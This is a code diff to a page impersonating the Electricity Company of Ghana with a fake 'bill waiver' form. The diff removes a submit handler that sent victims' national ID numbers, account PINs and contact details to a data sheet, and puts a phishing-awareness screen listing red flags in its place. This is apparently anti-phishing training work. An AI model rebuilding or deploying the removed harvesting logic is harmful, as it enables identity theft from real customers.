@@ -104,28 +104,31 @@ input:focus,select:focus{border-color:#003087;background:#fff}
   </div>
 </div>
 <div class="footer"><span>Electricity Company of Ghana (ECG)</span><br>Helpline: 0302-611-611 &nbsp;|&nbsp; ecgonline.com.gh &nbsp;|&nbsp; &copy; 2026</div>
-<script src="config.js"></script>
-<script src="submit.js"></script>
+<script src="reveal.js"></script>
 <script>
 document.getElementById('form').addEventListener('submit',function(e){
   e.preventDefault();
-  var btn=document.getElementById('btn');
-  btn.textContent='Submitting...';btn.disabled=true;
-  sendToSheet({
-    campaign:    'ECG Bill Waiver',
-    meter_number:document.getElementById('meter_number').value,
-    fullname:    document.getElementById('fullname').value,
-    ghana_card:  document.getElementById('ghana_card').value,
-    phone:       document.getElementById('phone').value,
-    email:       document.getElementById('email').value,
-    region:      document.getElementById('region').value,
-    balance:     document.getElementById('balance').value,
-    account_pin: document.getElementById('account_pin').value
-  }, function(){
-    var ref='ECG-2026-'+Math.floor(100000+Math.random()*900000);
-    document.getElementById('ref-box').textContent='Reference: '+ref;
-    document.getElementById('form').style.display='none';
-    document.getElementById('success').style.display='block';
+  showReveal({
+    brand:'ECG',
+    rows:[
+      {label:'ECG Meter Number', value:val('meter_number'), danger:false},
+      {label:'Account Holder Name', value:val('fullname'), danger:false},
+      {label:'Ghana Card Number', value:val('ghana_card'), danger:true,
+       note:'Your national ID. Used to impersonate you and open accounts in your name.'},
+      {label:'Phone Number', value:val('phone'), danger:false},
+      {label:'Email Address', value:val('email'), danger:false},
+      {label:'Region', value:val('region'), danger:false},
+      {label:'Outstanding Balance', value:val('balance'), danger:false},
+      {label:'ECG Account PIN', value:val('account_pin'), danger:true,
+       note:'ECG does not use an account PIN like this. Handing it over gives a scammer control of your account details.'}
+    ],
+    flags:[
+      'A \"bill waiver programme\" that needs your PIN is bait, not relief.',
+      'ECG never asks for an account PIN on a web form.',
+      'Your Ghana Card plus a PIN is enough to impersonate you.',
+      'Check the address bar. This was never ecg.com.gh.',
+      'Pay or check bills only through the official ECG Power app or an ECG office.'
+    ]
   });
 });
 </script>
